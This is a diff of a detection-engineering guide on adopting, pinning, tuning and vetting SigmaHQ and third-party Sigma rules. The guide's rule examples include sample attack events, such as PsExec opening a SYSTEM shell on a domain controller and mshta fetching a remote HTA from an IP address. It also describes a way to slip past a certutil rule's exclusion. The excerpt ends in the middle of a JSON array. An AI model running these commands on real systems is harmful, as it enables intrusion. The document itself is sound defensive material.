@@ -1,36 +1,36 @@
 ---
 icon: book
 title: Rule packs
-description: Pick a SigmaHQ release package, pull it in, and tune it without editing it.
-badges: ["SigmaHQ", "releases", "filters"]
+description: Start from a pinned SigmaHQ package, tune it with filters, and vet every rule from anywhere else.
+badges: ["SigmaHQ", "releases", "filters", "vetting"]
 ---
 
-The [SigmaHQ repository](https://github.com/SigmaHQ/sigma) holds more than 3,000 detection rules, and most teams meet Sigma by downloading all of them at once. That is the fastest way to bury an alert queue. The rules were written by hundreds of people for many different environments, and a rule that is quiet in one network can fire hundreds of times a day in the next because of one management tool.
+The [SigmaHQ repository](https://github.com/SigmaHQ/sigma) holds more than 3,000 rules, and importing all of them is the fastest way to bury an alert queue. A rule that is quiet in one network fires hundreds of times a day in the next because of one management tool. Start small with SigmaHQ's release packages, tune them without editing them, and put every rule from elsewhere through the same tests.
 
-The way out is to start with a small, trusted subset, deploy it, tune it, and then widen it one step at a time. SigmaHQ helps with this by publishing pre-built packages that cut the repository by rule status and level.
-
-This page explains which package to start with and why, and how to bring the rules in at a pinned version. It ends with silencing a noisy upstream rule without touching the upstream file.
+> [!TIP] Do this
+> 1. Download `sigma_core.zip` from the [latest release](https://github.com/SigmaHQ/sigma/releases/latest), or pin the repository at a release tag.
+> 2. Drop the rules whose log source you do not collect.
+> 3. Convert with a status gate: `sigma convert -t splunk -p splunk_windows -p pipelines/production-gate.yml -s rules/`
+> 4. Tune with [filter files](/docs/pipelines#filters-for-exclusions) that name upstream rules by `id`. Never edit an upstream rule.
+> 5. Before adopting any other rule, search SigmaHQ for the same behaviour.
 
 ## What SigmaHQ ships
 
-The repository is split into folders by rule type, and the type tells you how a rule is meant to be used. Generic rules in `rules/` describe a technique and should keep working for years. Emerging threat rules describe one campaign, exploit or malware family, so they are precise but lose value as the threat fades. Threat hunting rules are deliberately broad and are written as a starting point for an analyst, not as alerts.
+The folder tells you how a rule is meant to be used.
 
 | Folder | What it holds | Alert on it? |
 | --- | --- | --- |
-| `rules/` | Generic rules that detect a technique or behaviour, whoever uses it | Yes, by status and level |
-| `rules-emerging-threats/` | Rules for specific exploits, malware and threat actors, filed by year under `Exploits/`, `Malware/` and `TA/` | Yes, with review |
-| `rules-threat-hunting/` | Broad rules meant as hunting leads, mostly `low` and `medium` | No, run them as scheduled hunts |
-| `rules-placeholder/` | Templates whose values (for example `%Administrators%`) are filled in at conversion time | Only after you supply the values |
-| `rules-compliance/` | Rules for compliance checks such as CIS or NIST controls (only a handful today) | Your call |
-| `rules-dfir/` | Reserved for forensic rules, currently empty | Not yet |
-| `deprecated/` | Rules replaced or covered by another rule, with a summary in `deprecated.csv` | No |
-| `unsupported/` | Rules that cannot be used as written, often because of the old aggregation syntax | No |
+| `rules/` | Generic rules for a technique, whoever uses it | Yes, by status and level |
+| `rules-emerging-threats/` | Specific exploits, malware and actors, filed by year | Yes, with review |
+| `rules-threat-hunting/` | Broad hunting leads, mostly `low` and `medium` | No, run them as scheduled hunts |
+| `rules-placeholder/` | Templates such as `%Administrators%`, filled in at conversion | Only after you supply the values |
+| `deprecated/`, `unsupported/` | Replaced rules, and rules that cannot run as written | No |
 
-Two further fields decide where a rule sits inside a folder. The `status` field says how much the rule has been tested (`experimental`, `test` or `stable`, plus `deprecated` and `unsupported`), and `level` says how urgently a match should be reviewed, from `informational` up to `critical`. The [specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-rules-specification.md#level) is explicit that `high` and `critical` matches should lead to an immediate review, while `low` and `medium` are mostly informative. Every new SigmaHQ rule starts as `experimental`.
+`status` says how much a rule has been tested (`experimental`, `test`, `stable`), and every new rule starts as `experimental`. `level` runs from `informational` to `critical`, and the [specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-rules-specification.md#level) says `high` and `critical` matches should get an immediate review.
 
 ## Release packages
 
-Each SigmaHQ release is tagged with its date in the form `rYYYY-MM-DD`, and recent releases have come every one to three months. Every release on the [releases page](https://github.com/SigmaHQ/sigma/releases/latest) carries five ZIP files. The release workflow builds them by running the repository's own packaging script with these settings:
+Releases are tagged `rYYYY-MM-DD`, every one to three months, and each carries five ZIP files.
 
 | Package | File | Status | Level | Folders |
 | --- | --- | --- | --- | --- |
@@ -40,33 +40,27 @@ Each SigmaHQ release is tagged with its date in the form `rYYYY-MM-DD`, and rece
 | Emerging threats add-on | `sigma_emerging_threats_addon.zip` | `experimental` and up | `medium` and up | `rules-emerging-threats/` |
 | All rules | `sigma_all_rules.zip` | `experimental` and up | `medium` and up | `rules/` and `rules-emerging-threats/` |
 
-Three things are missing from every package, and the omissions are deliberate. No package contains `low` or `informational` rules, no package contains the threat hunting, placeholder or compliance folders, and despite its name the "All rules" package is not every rule. The [package notes](https://github.com/SigmaHQ/sigma/blob/master/Releases.md) say SigmaHQ does not recommend alerting on anything outside these packages.
+No package holds `low` or `informational` rules, or the hunting and placeholder folders. The [package notes](https://github.com/SigmaHQ/sigma/blob/master/Releases.md) advise against alerting on anything outside them. They also call Core's status "testing", but the value in rules and scripts is `test`.
 
-> [!NOTE] `test`, not `testing`
-> The package notes describe Core as status "testing", but the status value in rules and in the packaging script is `test`. Use `test` in your own tooling.
+## Choose a starting pack
 
-## Choosing a starting pack
+Start with Core alone. A Core deployment with a manageable queue proves your [log sources](/docs/sources), mappings and pipelines work. A Core+ deployment with 400 alerts on day one proves nothing, because mapping bugs and noisy rules look the same.
 
-Start with Core and nothing else, even if your team feels ready for more. Core rules have been in the repository long enough to reach `test` or `stable`, and they are rated `high` or `critical`, which means their authors expect a match to be worth an analyst's time. A Core deployment that produces a manageable queue tells you that your [log sources](/docs/sources), field mappings and pipelines work. A Core+ deployment that produces 400 alerts on day one tells you nothing, because you cannot separate mapping problems from genuinely noisy rules.
-
-Before you deploy even Core, drop the rules for log sources you do not collect. A rule for `product: windows, category: registry_set` converts without complaint into a query against an index that has no registry events. It then sits in your SIEM looking like coverage while matching nothing. Group the rules by `logsource`, compare the list with what your SIEM receives, and keep only the matches.
+Drop rules for log sources you do not collect first. A `registry_set` rule converts cleanly against an index with no registry events, then looks like coverage while matching nothing.
 
 > [!FIELD] CISA and FBI, 2023
-> In the Storm-0558 intrusion, a US agency spotted the attacker through Exchange Online `MailItemsAccessed` audit events, which at the time needed a premium licence. The joint [advisory AA23-193A](https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-193a) said the agencies knew of no other logs that would have caught the activity. A rule pack cannot help with a log you do not have, so check what your licences and audit settings produce.
+> In the Storm-0558 intrusion, a US agency caught the attacker through Exchange Online `MailItemsAccessed` audit events, which then needed a premium licence. [Advisory AA23-193A](https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-193a) knew of no other log that would have caught it. Check what your licences and audit settings produce before you count a rule as coverage.
 
-Widen in this order, and give each step a few weeks of tuning before the next:
+Widen in this order, with a few weeks of tuning per step:
 
 1. **Core**, restricted to log sources you collect.
-2. **Emerging threats add-on.** These rules are narrow and rarely noisy, and they matter most in the weeks after a disclosure, so adding them early is cheap.
-3. **Core+, one rule at a time.** The `medium` rules are where tuning work lives. Review each one against a few weeks of your own data before you enable it, rather than importing the whole package.
-4. **Core++ in shadow mode only.** Run `experimental` rules where their matches are recorded but nobody is paged, and promote individual rules once you have measured them. The [managing detections page](/docs/packs/managing) shows how.
+2. **Emerging threats add-on.** These rules are narrow and matter most in the weeks after a disclosure.
+3. **Core+, one rule at a time**, each checked against a few weeks of your data.
+4. **Core++ in shadow mode only**, promoting rules once measured, as [managing detections](/docs/packs/managing) shows.
 
-> [!FIELD] SigmaHQ, 2021
-> SigmaHQ's generic [Log4Shell rule](https://github.com/SigmaHQ/sigma/blob/master/rules-emerging-threats/2021/Exploits/CVE-2021-44228/web_cve_2021_44228_log4j.yml) is dated 10 December 2021, within days of the disclosure, and was last modified in February 2022. Its keyword list covers [obfuscated](/docs/deeper/obfuscation) lookups such as `${${lower:j}ndi:`, which attackers used to get past the first naive filters. Emerging threat rules are worth the most in exactly that window, which is why they come second in this list.
+## Build your own gate
 
-## Building your own package
-
-If none of the five packages fits, build your own. The packaging script is in the repository, and its options take either a list or a minimum for status and level. This command rebuilds Core from a checkout of a release tag:
+The packaging script takes a minimum status and level, so you can rebuild any package from a release tag:
 
 ```bash
 git clone --branch r2026-07-01 --depth 1 https://github.com/SigmaHQ/sigma.git
@@ -76,9 +70,7 @@ python3 tests/sigma-package-release.py \
   --rule-types generic --outfile sigma-custom.zip
 ```
 
-The rule types are `generic` (also `core` or `rules`), `et` (`emerging-threats`) and `th` (`threat-hunting`). The example in the package notes uses `--min-status testing` and `--types`, which the script rejects, so copy the flags above instead.
-
-You can also enforce the same gate at conversion time, which is useful when the rules come from several places. A [pySigma processing pipeline](/docs/pipelines) can refuse any rule below a given status or level with a `rule_failure` transformation and a `rule_attribute` condition. Run `sigma convert` with `-s` (`--skip-unsupported`) and the refused rules are listed as ignored instead of stopping the run.
+The example in the package notes uses `--min-status testing` and `--types`, which the script rejects, so copy the flags above. A [pipeline](/docs/pipelines) can enforce the same gate at conversion time for rules from any source, including your own:
 
 ```yaml [pipelines/production-gate.yml]
 name: Production gate
@@ -106,19 +98,17 @@ transformations:
 sigma convert -t splunk -p splunk_windows -p pipelines/production-gate.yml -s rules/
 ```
 
-The gate has an advantage over a pre-built ZIP: it applies to your own rules too, so a rule you wrote last week cannot reach production while it is still marked `experimental`.
+With `-s` (`--skip-unsupported`), refused rules are listed as ignored instead of stopping the run.
 
-## Pulling rules in
-
-There are three common ways to get SigmaHQ rules into your detection repository, and the right one depends on how much history and automation you want.
+## Pin and upgrade
 
 | Method | How | Good for |
 | --- | --- | --- |
-| Release ZIP | Download a package from the release page and unzip it into `rules/upstream/` | Small teams, and anyone who wants exactly what SigmaHQ curated |
-| Git submodule | `git submodule add https://github.com/SigmaHQ/sigma.git vendor/sigma`, then check out a release tag | Teams who want `git diff` between releases and a pinned commit in history |
-| Sparse checkout | `git clone --filter=blob:none --sparse`, then `git sparse-checkout set rules/windows rules-emerging-threats` | Large repositories that only need a few folders |
+| Release ZIP | Unzip a package into `rules/upstream/` | Small teams who want exactly what SigmaHQ curated |
+| Git submodule | `git submodule add https://github.com/SigmaHQ/sigma.git vendor/sigma` | `git diff` between releases and a pinned commit |
+| Sparse checkout | `git clone --filter=blob:none --sparse`, then `git sparse-checkout set rules/windows rules-emerging-threats` | Large repositories that need a few folders |
 
-Whichever you choose, pin a release tag and never track `master`. A pinned tag makes every upgrade a deliberate change that goes through review, and it means the rules in production are exactly the rules in your repository. With a submodule, pinning is one command:
+Pin a release tag and never track `master`, so every upgrade goes through review:
 
 ```bash
 git -C vendor/sigma fetch --tags
@@ -127,9 +117,7 @@ git add vendor/sigma
 git commit -m "Pin SigmaHQ rules to r2026-07-01"
 ```
 
-## Updating to a new release
-
-An upgrade is a code review, not a download. Between two releases, rules are added, rewritten, promoted from `experimental` to `test`, and moved to `deprecated/`. Each of those can change your alert volume, so look at the difference before you merge it. With a submodule, git shows it directly:
+Review the difference before you merge an upgrade:
 
 ```bash
 cd vendor/sigma
@@ -137,18 +125,13 @@ git diff --stat r2026-04-01 r2026-07-01 -- rules/ rules-emerging-threats/
 git diff --name-status r2026-04-01 r2026-07-01 -- deprecated/
 ```
 
-Pay most attention to three kinds of change. Rules that moved into `deprecated/` disappear from the release packages, so a rule you relied on can vanish silently, and you need to find its replacement before you upgrade. Rules whose `detection` block changed may now match more, and their `modified` date tells you which ones to check. Rules promoted from `experimental` to `test` move into packages such as Core+, so if you select rules by package or by a status gate, they start alerting without anyone having written a line of code.
+Three changes move your alert volume. Rules moved to `deprecated/` vanish from the packages, so find their replacements first. Rules with a new `modified` date may match more. Rules promoted from `experimental` to `test` enter Core+ and your status gate without anyone writing code. Run the new release against your stored [test events](/docs/first-rule#prove-it-with-events) before you deploy.
 
-Run the new release against your stored test events, and against a week of real data if your SIEM allows it, before you deploy. The [testing page](/docs/testing) covers how to keep those events alongside the rules.
+## Tune without editing
 
-## Tuning without editing upstream
+Editing an upstream rule means merging every future release into your copy by hand, and most teams then stop upgrading. Keep upstream rules byte-for-byte identical and put exceptions in [Sigma filters](/docs/pipelines#filters-for-exclusions) that name rules by `id`.
 
-Once the rules are in, the first instinct is to open a noisy rule and add an exclusion to it. Resist it. The moment you edit an upstream file, every future release has to be merged by hand into your copy, and most teams eventually stop upgrading. Keep upstream rules byte-for-byte identical to the release, and put your environment's exceptions in [Sigma filters](/docs/pipelines/filters), which name the rules they apply to by `id`.
-
-> [!FIELD] CISA, NSA, FBI and partners, 2024
-> The joint guidance on [living off the land techniques](https://www.cisa.gov/resources-tools/resources/identifying-and-mitigating-living-land-techniques), written after the Volt Typhoon intrusions, found that many organisations lack baselines of normal administrative activity. Without one, a rule on an admin tool such as PsExec cannot tell your patching job from an attacker, and each filter you write is a piece of that baseline.
-
-The rule below is SigmaHQ's own PsExec rule (`730fc21b-eaff-474b-ad23-90fd265d4988`), with its references and regression test path trimmed for space. It is a `medium` rule, so it ships in Core+ but not in Core, and its listed false positive is "Administrative scripts". In this environment, a patch orchestration tool runs PsExec every night from two patching servers as the service account `svc_patch`. The filter was written when there was only one patching server, `PATCH01`, and `PATCH02` was added last month.
+Below is SigmaHQ's `medium` PsExec rule, trimmed for space. A patch tool runs PsExec nightly as `svc_patch` from two servers. The filter was written when only `PATCH01` existed, and `PATCH02` arrived last month.
 
 ```sigma live targets="splunk,esql,esql@ecs_windows" focus="16-20"
 title: Psexec Execution
@@ -177,11 +160,11 @@ level: medium
 ```
 ```json events
 [
-  {"_expect": true, "_note": "attacker", "Computer": "WS-0142", "User": "CONTOSO\\jsmith", "Image": "C:\\Users\\jsmith\\AppData\\Local\\Temp\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "psexec.exe -accepteula \\\\FS01 -s cmd.exe"},
-  {"_expect": true, "_note": "renamed copy", "Computer": "WS-0142", "User": "CONTOSO\\jsmith", "Image": "C:\\ProgramData\\svc.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "svc.exe -accepteula \\\\FS01 -s cmd.exe"},
-  {"_expect": false, "_note": "PATCH01 job", "Computer": "PATCH01", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Program Files\\Contoso\\Patch\\orchestrator.exe", "CommandLine": "psexec.exe -accepteula \\\\WS-0142 -s C:\\Patch\\install.cmd"},
-  {"_expect": false, "_note": "PATCH02 job", "Computer": "PATCH02", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Program Files\\Contoso\\Patch\\orchestrator.exe", "CommandLine": "psexec.exe -accepteula \\\\WS-0187 -s C:\\Patch\\install.cmd"},
-  {"_expect": true, "_note": "stolen account", "Computer": "PATCH01", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "psexec.exe -accepteula \\\\DC01 -s cmd.exe"}
+  {"_expect": true, "_note": "An attacker on jsmith's workstation runs PsExec from Temp against FS01", "Computer": "WS-0142", "User": "CONTOSO\\jsmith", "Image": "C:\\Users\\jsmith\\AppData\\Local\\Temp\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "psexec.exe -accepteula \\\\FS01 -s cmd.exe"},
+  {"_expect": true, "_note": "The attacker runs a renamed PsExec copy from ProgramData against FS01", "Computer": "WS-0142", "User": "CONTOSO\\jsmith", "Image": "C:\\ProgramData\\svc.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "svc.exe -accepteula \\\\FS01 -s cmd.exe"},
+  {"_expect": false, "_note": "The patch orchestrator on PATCH01 pushes an install script with PsExec", "Computer": "PATCH01", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Program Files\\Contoso\\Patch\\orchestrator.exe", "CommandLine": "psexec.exe -accepteula \\\\WS-0142 -s C:\\Patch\\install.cmd"},
+  {"_expect": false, "_note": "The patch orchestrator on PATCH02 pushes an install script with PsExec", "Computer": "PATCH02", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Program Files\\Contoso\\Patch\\orchestrator.exe", "CommandLine": "psexec.exe -accepteula \\\\WS-0187 -s C:\\Patch\\install.cmd"},
+  {"_expect": true, "_note": "An attacker with the stolen patch account opens a shell on DC01", "Computer": "PATCH01", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "psexec.exe -accepteula \\\\DC01 -s cmd.exe"}
 ]
 ```
 ```yaml filter focus="6-12"
@@ -199,13 +182,13 @@ filter:
   condition: not selection
 ```
 
-The first two events are what the rule is for: an interactive user running PsExec against a file server, once under its own name and once renamed to `svc.exe`, which the `OriginalFileName` check still catches. The `PATCH01` job is excluded by the filter. The `PATCH02` job is the same job from the new server, and it shows in red because the filter only names `PATCH01`.
+The first two events are what the rule is for, and the renamed `svc.exe` is still caught by `OriginalFileName`. The `PATCH02` job is a **False positive** because the filter only names `PATCH01`.
 
-Before reading on, open the filter tab and fix it so that the `PATCH02` job is excluded and every other event still behaves as expected. The last event matters here. It is `svc_patch` running PsExec on `PATCH01` against a domain controller, but from `cmd.exe` rather than from the orchestrator, which is what an attacker who stole the service account's password would do.
+Before reading on, try to fix the filter so the `PATCH02` job is excluded and every other event behaves as expected. Watch the last event: `svc_patch` on `PATCH01` launching PsExec from `cmd.exe` instead of the orchestrator, which is what an attacker with the stolen password would do.
 
 ## The tuned filter
 
-The fix is to turn `Computer` into a list. Sigma treats a list of values as "any of these", while the separate fields in the selection must all match, so the filter now reads "one of the two patching servers, and the patch account, and the orchestrator as parent".
+Turn `Computer` into a list. A list means "any of these", while separate fields must all match, so the filter reads "either patching server, and the patch account, and the orchestrator as parent".
 
 ```sigma live targets="splunk,esql,esql@ecs_windows" focus="16-20"
 title: Psexec Execution
@@ -234,11 +217,11 @@ level: medium
 ```
 ```json events
 [
-  {"_expect": true, "_note": "attacker", "Computer": "WS-0142", "User": "CONTOSO\\jsmith", "Image": "C:\\Users\\jsmith\\AppData\\Local\\Temp\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "psexec.exe -accepteula \\\\FS01 -s cmd.exe"},
-  {"_expect": true, "_note": "renamed copy", "Computer": "WS-0142", "User": "CONTOSO\\jsmith", "Image": "C:\\ProgramData\\svc.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "svc.exe -accepteula \\\\FS01 -s cmd.exe"},
-  {"_expect": false, "_note": "PATCH01 job", "Computer": "PATCH01", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Program Files\\Contoso\\Patch\\orchestrator.exe", "CommandLine": "psexec.exe -accepteula \\\\WS-0142 -s C:\\Patch\\install.cmd"},
-  {"_expect": false, "_note": "PATCH02 job", "Computer": "PATCH02", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Program Files\\Contoso\\Patch\\orchestrator.exe", "CommandLine": "psexec.exe -accepteula \\\\WS-0187 -s C:\\Patch\\install.cmd"},
-  {"_expect": true, "_note": "stolen account", "Computer": "PATCH01", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "psexec.exe -accepteula \\\\DC01 -s cmd.exe"}
+  {"_expect": true, "_note": "An attacker on jsmith's workstation runs PsExec from Temp against FS01", "Computer": "WS-0142", "User": "CONTOSO\\jsmith", "Image": "C:\\Users\\jsmith\\AppData\\Local\\Temp\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "psexec.exe -accepteula \\\\FS01 -s cmd.exe"},
+  {"_expect": true, "_note": "The attacker runs a renamed PsExec copy from ProgramData against FS01", "Computer": "WS-0142", "User": "CONTOSO\\jsmith", "Image": "C:\\ProgramData\\svc.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "svc.exe -accepteula \\\\FS01 -s cmd.exe"},
+  {"_expect": false, "_note": "The patch orchestrator on PATCH01 pushes an install script with PsExec", "Computer": "PATCH01", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Program Files\\Contoso\\Patch\\orchestrator.exe", "CommandLine": "psexec.exe -accepteula \\\\WS-0142 -s C:\\Patch\\install.cmd"},
+  {"_expect": false, "_note": "The patch orchestrator on PATCH02 pushes an install script with PsExec", "Computer": "PATCH02", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Program Files\\Contoso\\Patch\\orchestrator.exe", "CommandLine": "psexec.exe -accepteula \\\\WS-0187 -s C:\\Patch\\install.cmd"},
+  {"_expect": true, "_note": "An attacker with the stolen patch account opens a shell on DC01", "Computer": "PATCH01", "User": "CONTOSO\\svc_patch", "Image": "C:\\Tools\\Sysinternals\\psexec.exe", "OriginalFileName": "psexec.c", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "psexec.exe -accepteula \\\\DC01 -s cmd.exe"}
 ]
 ```
 ```yaml filter focus="8-14"
@@ -258,12 +241,232 @@ filter:
   condition: not selection
 ```
 
-The upstream rule is still exactly as SigmaHQ published it, so the next release can replace it without a merge. The exception lives in one reviewed file, and when a third patching server arrives, the change is a one-line pull request that names the server.
+The upstream rule is untouched, so the next release replaces it without a merge. A third patching server is a one-line pull request. If your SIEM has an asset group for patching servers, a [processing pipeline](/docs/pipelines#scoping-to-hosts) can swap the list for a lookup. After a week in production, sort rules by alert count and write one filter each for the top five.
 
-A host list in a filter goes stale, and that is the trade-off for keeping it readable. If your SIEM has a lookup table or an asset group for patching servers, a [processing pipeline](/docs/pipelines/scope) can replace the list with a lookup, so new servers are covered as soon as the asset inventory knows about them.
+## Other rule sources
 
-> [!TIP] Tune the noisiest rules first
-> After a week in production, sort your rules by alert count. A handful of rules usually produce most of the volume, and one filter each for the top five does more for the queue than reviewing every rule in the pack.
+Outside SigmaHQ, rule quality varies widely. A SigmaHQ rule has passed schema checks, review and tests against baseline Windows logs. A rule from a blog post may never have run against one event.
+
+| Source | Format and quality notes |
+| --- | --- |
+| [Hayabusa rules](https://github.com/Yamato-Security/hayabusa-rules) | SigmaHQ copies for an EVTX scanner, with concrete `Channel` and `EventID` and new rule IDs |
+| [Chainsaw](https://github.com/WithSecureLabs/chainsaw) | Runs a SigmaHQ checkout over EVTX with a mapping file; its own `rules/` use a Chainsaw format |
+| [The DFIR Report](https://github.com/The-DFIR-Report/Sigma-Rules) | Public rules now go straight to SigmaHQ, so search there for the report's name |
+| Researcher repositories such as [mdecrevoisier/SIGMA-detection-rules](https://github.com/mdecrevoisier/SIGMA-detection-rules) | Good ideas, often older syntax and local field names |
+| Threat reports and blog posts | Written fast for one sample, rarely tested on benign data |
+
+Hayabusa's copies follow the forking convention, with a new `id` and `related: type: derived` back to SigmaHQ, but they target raw Security events such as 5156 with `Application` and `%%14592`. Use them with Hayabusa. For your SIEM, convert the SigmaHQ original that `related` points to, so your filters still apply: a filter names rules by `id` and does not follow a copy.
+
+Treat report rules as emerging threats. Run them over the last 30 to 90 days, expect to retire them within months, and generalise any that describe behaviour into a maintained rule.
+
+## Community platforms
+
+[detections.ai](https://detections.ai/), run by System Two Security, holds a shared library its [about page](https://detections.ai/about) puts at more than 20,000 detections across Sigma, KQL, SPL, YARA and other languages. It adds an AI assistant that drafts rules from a pasted report, and a translator between languages. The [Community tier](https://detections.ai/pricing) is free, and Enterprise adds team workspaces and SIEM deployment at an unpublished price. After Microsoft's ClickFix research, one analyst [found 52 results](https://mikecybersec.medium.com/detecting-clickfixing-with-detections-ai-community-sourced-detections-ecc774adabf9) for the technique there. That speed is its strength, and 52 untested rules is its risk.
+
+An AI draft fails the way a rushed human does, with more confidence: invented or wrong-schema fields such as `NewProcessName` in a Sysmon rule, values copied from one sample, and missing modifiers. Translation adds case, escaping and word-matching differences, such as KQL `has` against `contains`, which pySigma's [backends](https://github.com/SigmaHQ/pySigma) encode in tested code. Use the platform as a search engine and drafting tool, and test what you take like your own rules.
+
+[SOC Prime](https://socprime.com/) sells a Sigma rule marketplace. Its [community tier](https://help.socprime.com/en/articles/6258420-community) shows metadata for every rule, but most rule code is Premium and unlocked from a shared balance, so you cannot read the logic before you pay. For translation alone, pySigma and [Uncoder IO](https://github.com/UncoderIO/Uncoder_IO) are free.
+
+Whatever the source, keep a Sigma copy of each rule you adopt. The SIEM query is build output with pipelines and filters folded in, and the Sigma rule is what two analysts can review.
+
+## Vendor repositories
+
+None of these is Sigma, but each is tested across many customers. Read them for logic, exclusions and investigation notes, then write what you keep as Sigma.
+
+| Repository | Format | Licence | Worth reading for |
+| --- | --- | --- | --- |
+| [elastic/detection-rules](https://github.com/elastic/detection-rules) | TOML with KQL, EQL or ES\|QL | Elastic License 2.0 | Investigation guides in each rule's `note` |
+| [splunk/security_content](https://github.com/splunk/security_content) | YAML with SPL | Apache 2.0 | Risk scoring, filter macros, tests on recorded attack data |
+| [Azure/Azure-Sentinel](https://github.com/Azure/Azure-Sentinel) | YAML with KQL | MIT | Analytic rules, and Defender hunting queries under `Hunting Queries/Microsoft 365 Defender/` |
+
+The old [Defender hunting queries repository](https://github.com/microsoft/Microsoft-365-Defender-Hunting-Queries) is deprecated in favour of Azure-Sentinel. Defender queries use `DeviceProcessEvents`, while Sentinel rules often query `SecurityEvent` or ASIM, so check which one a query targets.
+
+## Licences
+
+SigmaHQ uses the [Detection Rule License 1.1](https://github.com/SigmaHQ/Detection-Rule-License), which allows commercial use with two duties. Shared rules must keep the author, a link and the licence, and alerts from the rules must keep the author. Put the rule's `author` field in your alert output and keep it when you fork.
+
+MIT and Apache 2.0 ask for the notice to travel with the content. The [Elastic License 2.0](https://github.com/elastic/detection-rules/blob/main/LICENSE.txt) forbids offering the software as a hosted or managed service, which matters to MSSPs. Commercial platforms decide whether you may publish what you unlocked. Record each rule's source and licence before you commit it.
+
+## Vet a third-party rule
+
+1. **Search SigmaHQ first.** If a maintained rule exists, adopt it and keep the extra ideas as a fork with `related: type: derived`.
+2. **Validate it.** Run `sigma check --fail-on-issues` and `yamllint`. pySigma rejects the old `| count() by` aggregation, so rewrite it as a [correlation](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-correlation-rules-specification.md). yamllint's `key-duplicates` catches a second `CommandLine|contains:` key that silently drops the first list.
+3. **Check its log source and fields.** A `pipe_created` rule needs Sysmon event 17 or 18. `NewProcessName` under `process_creation` bypasses your pipeline mapping.
+4. **Read the condition and modifiers.** Look for `1 of` where the author meant `all of`, and for path values without `|endswith`.
+5. **Attack the exclusions.** Ask whether an attacker can make their event satisfy each filter.
+6. **Check the level and false positives.** A rule that fires on every `whoami` is not `high`, and `Unknown` means the testing is yours.
+7. **Test it on events.** Keep one event it must match and one benign event from your data it must ignore.
+8. **Shadow it** against 30 days of history before it can page anyone.
+
+Step 5 catches more than you expect. The Azure-Sentinel rule [CertUtil Used for File Download](https://github.com/Azure/Azure-Sentinel/blob/master/Solutions/Endpoint%20Threat%20Protection%20Essentials/Analytic%20Rules/Certutil-Download-Abuse.yaml) excludes any command line containing one of four Microsoft hosts, so an attacker URL with `download.microsoft.com` in its path is excluded too.
+
+## A rule that matches nothing
+
+This rule circulates after phishing campaigns: Office starting a script host or LOLBin, rated `high`. It converts cleanly and the query looks plausible.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-15"
+title: Office application spawns script host
+id: 9b2f6c41-3e8d-4a57-b0c9-1d7e5f3a8b20
+status: experimental
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    ParentImage:
+      - 'winword.exe'
+      - 'excel.exe'
+    Image|endswith:
+      - '\wscript.exe'
+      - '\mshta.exe'
+      - '\rundll32.exe'
+  condition: selection
+falsepositives:
+  - Unknown
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "A malicious Word document launches mshta to fetch a remote HTA", "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", "Image": "C:\\Windows\\System32\\mshta.exe", "CommandLine": "mshta.exe http://203.0.113.7/a.hta"},
+  {"_expect": true, "_note": "A malicious Excel workbook runs rundll32 to load a DLL from Public", "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE", "Image": "C:\\Windows\\System32\\rundll32.exe", "CommandLine": "rundll32.exe C:\\Users\\Public\\x.dll,Start"},
+  {"_expect": false, "_note": "A user opens display settings, so Explorer starts rundll32", "ParentImage": "C:\\Windows\\explorer.exe", "Image": "C:\\Windows\\System32\\rundll32.exe", "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL desk.cpl"},
